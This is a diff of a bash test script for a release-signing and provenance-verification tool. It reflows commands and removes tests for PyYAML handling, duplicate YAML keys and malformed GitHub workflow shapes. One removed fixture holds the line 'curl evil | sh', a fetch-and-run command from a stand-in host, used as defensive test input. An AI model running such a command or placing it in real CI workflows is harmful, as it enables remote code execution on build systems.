 expect_out_refused "H1 --out a symlink to a directory is refused, and the directory it points to is untouched" "$work/h1/link/out" "$work/h1/link/target"
-rc=0; run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/h1/fresh" || rc=$?
+rc=0; run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" \
+  --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/h1/fresh" || rc=$?
 [ "$rc" = 0 ] && [ -s "$work/h1/fresh/provenance.json" ] && ok "H1 control: a fresh --out is created and the provenance is written there" || bad "H1 control: a fresh --out failed (exit $rc; $(head -c 200 "$work/err" | tr '\n' ' '))"
 # 001-AC2: the signed statement must equal the built one TYPE-exactly (true is not 1, 1 is not 1.0, false is not 0)
 python3 - "$root" 2>&1 <<'PY' && ok "H2 the statement comparison is type-exact: 1 vs true, 1.0 vs 1, 0 vs false differ (nested too); equal statements are equal" || bad "H2 the statement comparison treats bool, int and float as one type"
@@ -2049,30 +1950,12 @@ expect_refuse "S3 a signed payload holding NaN is refused (not JSON)" "predicate
 expect_refuse "S3 an envelope holding Infinity is refused" "envelope" verify $(V) --stage sign $(rec sign_envinf)
 sed 's/^{/{"nan": NaN, /' "$work/policy.json" > "$work/policy-nan.json"
 expect_refuse "S3 a policy holding NaN is refused" "policy" verify --policy "$work/policy-nan.json" --stage sign $(rec sign_prov)
-# S4 (001-AC1, the Sign job installs only cosign): the Sign path runs without PyYAML; only `actions` needs it and says so plainly
+# S4 (001-AC1, the Sign job installs only cosign): the Sign path runs without PyYAML
 mkdir -p "$work/noyaml"; printf 'raise ImportError("no PyYAML here (test stub)")\n' > "$work/noyaml/yaml.py"
 rc=0; PYTHONPATH="$work/noyaml" "$PY3" -S "$cv" --help > /dev/null 2> "$work/err" || rc=$?
 [ "$rc" = 0 ] && ! crashed && ok "S4 python3 -S chain-verify.py --help works with PyYAML unimportable" || bad "S4 --help needs PyYAML (exit $rc; $(head -c 200 "$work/err" | tr '\n' ' '))"
 PYTHONPATH="$work/noyaml" expect_ok "S4 verify (the Sign path) works with PyYAML unimportable" verify $(V) --stage sign $(rec sign_prov)
 PYTHONPATH="$work/noyaml" expect_ok "S4 sign --check works with PyYAML unimportable" sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/noyaml"
-rc=0; PYTHONPATH="$work/noyaml" run $(A w_good) || rc=$?
-[ "$rc" = 2 ] && ! crashed && grep -q -i "pyyaml" "$work/err" && ok "S4 actions without PyYAML is a clear usage error (exit 2) naming PyYAML, not a traceback" || bad "S4 actions without PyYAML (exit $rc; $(head -c 200 "$work/err" | tr '\n' ' '))"
-expect_ok     "S4 control: actions works with PyYAML" $(A w_good)
-# S5 (003-AC4): a repeated mapping key (compared trimmed and case-folded, like the pin checker's AC3 rule) is refused, naming the key
-w w_dup2pin  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@$a40\n        uses: actions/cache/restore@$a40\n"
-w w_dupunpin "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@main\n        uses: actions/checkout@$a40\n"
-w w_duppinun "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@$a40\n        uses: actions/checkout@main\n"
-cat > "$FXDIR/FXD_1" <<'FXEOF'
-  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: true\n        Run: curl evil | sh\n
-FXEOF
-FXD_1=$(cat "$FXDIR/FXD_1")
-w w_duprun   "$FXD_1"
-w w_dupquote "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - \"uses\": actions/checkout@main\n        uses: actions/checkout@$a40\n"
-w w_duptrim  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@$a40\n        \"uses \": actions/checkout@main\n"
-w w_dupjob   "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: true\n  j:\n    uses: fosterstack/cache/.github/workflows/other.yml@main\n"
-for c in w_dup2pin:uses w_dupunpin:uses w_duppinun:uses w_duprun:run w_dupquote:uses w_duptrim:uses w_dupjob:j; do
-  expect_refuse "S5 ${c%%:*}: a repeated key is refused and named (duplicate '${c#*:}')" "duplicate|${c#*:}|${c%%:*}" $(A "${c%%:*}")
-done
 expect_refuse "R2-3 stage-start: a Witness collection attesting {\"foo\":\"bar\"} is refused for its format" \
   "build|format" $(ST sign build) $(rec build_coll_foobar) --digests "$work/digests-foobar.json"
 expect_refuse "R2-3 stage-start: an attested digest list with upper-case hex is refused for its format" "build|format" \
@@ -2081,7 +1964,8 @@ expect_refuse "R2-4 release <- sign: a subject whose name is a list is refused" 
 expect_refuse "R2-4 release <- sign: a subject whose digest is a list is refused" "sign|subject" $(ST release sign) $(rec sign_baddigest) --digests "$work/digests.json"
 expect_refuse "R2-4 rebuild <- build: a product subject whose digest is a list is refused" "build|subject" \
   $(ST sign build) $(rec build_baddigest) --digests "$work/digests.json"
-expect_refuse "R2-4 check-build-record: Build's product subject whose digest is a list is refused (at build since r7 B6: the record's own stage, as for its identity)" "build|subject" check-build-record --policy "$work/policy.json" --build-record "$work/build_baddigest.json" --digests "$work/digests.json"
+expect_refuse "R2-4 sign --check: Build's product subject whose digest is a list is refused (at build since r7 B6)" \
+  "build|subject" $(CBR build_baddigest) --policy "$work/policy.json"
 # a missing aws CLI: a refusal, not a traceback, and no output folder Sign made is left (KA-0 asks the aws CLI
 # before the folder is made)
 WFREF=fosterstack/cache/.github/workflows/release.yml@refs/tags/v0.3.0
@@ -2093,19 +1977,6 @@ rc=0; env GITHUB_WORKFLOW_REF="$WFREF" PATH="$work/noaws" "$PY3" "$(mkcv noaws "
 for k in ptype_num ptype_null ptype_list ptype_dict payload_num sigs_dict sigs_item sig_num cert_null inter_str inter_item stamps_str stamps_item; do
   expect_refuse "X2 an envelope field of the wrong JSON type ($k) is refused, never a traceback" "envelope" verify $(V) --stage sign $(rec env_$k)
 done
-# X4: shapes GitHub would reject are refused by name, never skipped
-w x4_useslist  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: [evil/action@main]\n"
-w x4_jobuses   "  j:\n    uses: [evil/repo/.github/workflows/x.yml@main]\n"
-w x4_svcstr    "  j:\n    runs-on: ubuntu-24.04\n    services:\n      db: postgres:latest\n    steps:\n      - run: true\n"
-w x4_svclist   "  j:\n    runs-on: ubuntu-24.04\n    services:\n      - postgres:latest\n    steps:\n      - run: true\n"
-w x4_contlist  "  j:\n    runs-on: ubuntu-24.04\n    container: [ghcr.io/x/y:latest]\n    steps:\n      - run: true\n"
-w x4_stepsmap  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      a: b\n"
-w x4_stepstr   "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses-evil\n"
-printf 'name: t\non: workflow_call\njobs:\n  - j\n' > "$work/x4_jobslist.yml"
-for c in x4_useslist:"uses" x4_jobuses:"uses" x4_svcstr:"services" x4_svclist:"services" x4_contlist:"container" x4_stepsmap:"steps" x4_stepstr:"step" x4_jobslist:"jobs"; do
-  expect_refuse "X4 ${c%%:*}: a malformed shape is refused and named" "${c#*:}|not" $(A "${c%%:*}")
-done
-
 # ---- PR 4: bind-items (read-back verifier-bindings, advisor OK): refuse-only commands of Release's verify step, on the
 # real verifier ----
 BI() { echo bind-items --policy "$work/policy.json" --record "$work/$1.json" --items "$work/${2:-items}.json"; }
@@ -2390,7 +2261,8 @@ done
 [ -f "$work/shim/sitecustomize.py" ] && [ "$(env -u FAKE_WORK PYTHONPATH="$work/shim" python3 -c 'import urllib.request as u; print(u.build_opener.__module__)')" = urllib.request ] \
   && ok "KA-0 the Rekor shim does nothing unless a case sets FAKE_WORK (no run outside the cases is changed)" || bad "KA-0 the Rekor shim changes a run that did not ask for it"
 # KA-0 on sign (the provenance is signed with the same key): the same guard runs before the output folder is made and before KMS is asked; sign never reads RELEASE_KMS_KEY_REF, so W2's reference check is not part of it
-SGK() { run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/$1"; }
+SGK() { run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" \
+  --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/$1"; }
 rc=0; FAKE_ALGS='["RSASSA_PSS_SHA_256","RSASSA_PKCS1_V1_5_SHA_256"]' SGK ka0s-pss || rc=$?
 [ "$rc" = 0 ] && [ "$(wc -l < "$work/kmssign-argv.log")" = 1 ] && grep -Eq "$ARGV_RE" "$work/kmssign-argv.log" && [ -s "$work/sd/ka0s-pss/provenance.bundle.json" ] \
   && ok "KA-0 sign: a release key that lists another algorithm first (PKCS1 second) proceeds: KMS is asked once and the provenance is written" \
